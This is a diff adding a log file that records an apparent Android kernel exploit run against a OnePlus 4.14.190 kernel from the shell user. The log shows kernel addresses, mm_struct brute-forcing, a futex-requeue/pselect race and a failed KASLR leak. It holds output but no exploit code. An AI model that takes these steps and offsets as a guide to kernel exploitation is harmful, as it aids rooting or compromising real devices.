@@ -1,0 +1,89 @@
+[20:40:17.129] [+] preload starting pid=32545
+
+[32m[+] [0mpreload starting pid=32545
+[20:40:17.133] uid_before=2000 gid=2000 euid=2000
+
+[32m[+] [0mstartup context pid=32545 uid=2000 euid=2000 gid=2000 egid=2000 attr=u:r:shell:s0 enforce=1
+[20:40:17.143] [+] startup context pid=32545 uid=2000 euid=2000 gid=2000 egid=2000 attr=u:r:shell:s0 enforce=1
+
+[32m[+] [0mstartup limits pid=32545 NoNewPrivs=0 Seccomp=0 Seccomp_filters=?
+[20:40:17.153] [+] startup limits pid=32545 NoNewPrivs=0 Seccomp=0 Seccomp_filters=?
+
+[32m[+] [0mbuild config pid=32545 label=oneplus_guacamole_4.14.190 slide=pselect main=pselect
+[20:40:17.162] [+] build config pid=32545 label=oneplus_guacamole_4.14.190 slide=pselect main=pselect
+
+[32m[+] [0mp0 profile pid=32545 phys_offset=0000000080000000 kernel_phys_load=0000000088080000 delta=0000000008080000 slide_logger=ffffff800a412c90 bootid_data=ffffff800a6eaf68 init_task=ffffff800a41d080 root_tg=ffffff800a637f80 sysctl_bootid=ffffff800a6eaf68
+[20:40:17.171] [+] p0 profile pid=32545 phys_offset=0000000080000000 kernel_phys_load=0000000088080000 delta=0000000008080000 slide_logger=ffffff800a412c90 bootid_data=ffffff800a6eaf68 init_task=ffffff800a41d080 root_tg=ffffff800a637f80 sysctl_bootid=ffffff800a6eaf68
+
+[33m[*] [0mparameters cpu (16) mm_struct sz (380) mm slab order (3) thread cnt (8) collisions (2) mte disabled
+[20:40:19.905] [*] parameters cpu (16) mm_struct sz (380) mm slab order (3) thread cnt (8) collisions (2) mte disabled
+
+[33m[*] [0mstart finding collisisons
+[20:40:22.234] [*] start finding collisisons
+
+[33m[*] [0mtarget    000000723544a0c8
+[20:40:22.243] [*] target    000000723544a0c8
+
+[33m[*] [0m  0000005f44c999d8
+[20:40:23.022] [*]   0000005f44c999d8
+
+[33m[*] [0mfound 1 collisisons
+[20:40:23.028] [*] found 1 collisisons
+
+[33m[*] [0mstart bruteforcing
+[20:40:23.978] [*] start bruteforcing
+
+[33m[*] [0m[  1] start finding mm_struct [ffffff8000000000-ffffff8040000000]
+[33m[*] [0m[  0] start finding mm_struct [ffffff8000000000-ffffff8040000000]
+[33m[*] [0m[  2] start finding mm_struct [ffffff8000000000-ffffff8040000000]
+[33m[*] [0m[  3] start finding mm_struct [ffffff8000000000-ffffff8040000000]
+[33m[*] [0m[  4] start finding mm_struct [ffffff8000000000-ffffff8040000000]
+[33m[*] [0m[  5] start finding mm_struct [ffffff8000000000-ffffff8040000000]
+[33m[*] [0m[  7] start finding mm_struct [ffffff8000000000-ffffff8040000000]
+[33m[*] [0m[  6] start finding mm_struct [ffffff8000000000-ffffff8040000000]
+[20:40:23.988] [*] [  1] start finding mm_struct [ffffff8000000000-ffffff8040000000]
+
+[20:40:23.988] [*] [  0] start finding mm_struct [ffffff8000000000-ffffff8040000000]
+
+[20:40:23.989] [*] [  2] start finding mm_struct [ffffff8000000000-ffffff8040000000]
+
+[20:40:23.989] [*] [  3] start finding mm_struct [ffffff8000000000-ffffff8040000000]
+
+[20:40:23.989] [*] [  4] start finding mm_struct [ffffff8000000000-ffffff8040000000]
+
+[20:40:23.989] [*] [  5] start finding mm_struct [ffffff8000000000-ffffff8040000000]
+
+[20:40:23.990] [*] [  7] start finding mm_struct [ffffff8000000000-ffffff8040000000]
+
+[20:40:23.990] [*] [  6] start finding mm_struct [ffffff8000000000-ffffff8040000000]
+
+[33m[*] [0mdone
+[20:40:24.045] [*] done
+
+[32m[+] [0mslide child context route=pselect pid=7983 uid=2000 euid=2000 gid=2000 egid=2000 attr=u:r:shell:s0 enforce=1
+[20:40:26.116] [+] slide child context route=pselect pid=7983 uid=2000 euid=2000 gid=2000 egid=2000 attr=u:r:shell:s0 enforce=1
+
+[33m[*] [0mslide waiter pre-requeue-wait
+[20:40:26.130] [*] slide waiter pre-requeue-wait
+
+[33m[*] [0mslide waiter post-requeue-wait
+[33m[*] [0mslide waiter pre-pselect
+[20:40:29.130] [*] slide waiter post-requeue-wait
+
+[20:40:29.142] [*] slide waiter pre-pselect
+
+[33m[*] [0mslide sigreturn route done calls=1 sched_ok=1
+[20:40:29.197] [*] slide sigreturn route done calls=1 sched_ok=1
+
+[33m[*] [0mslide waiter post-pselect
+[20:40:29.206] [*] slide waiter post-pselect
+
+[31m[-] [0mslide bad leaked pointer=e74a244914c3806f
+[20:40:30.133] [-] slide bad leaked pointer=e74a244914c3806f
+
+[31m[-] [0mslide attempt 1 failed n=0 status=256
+[20:40:30.155] [-] slide attempt 1 failed n=0 status=256
+
+[31m[!] [0mslide kaslr leak failed
+[20:40:30.165] [!] slide kaslr leak failed
+
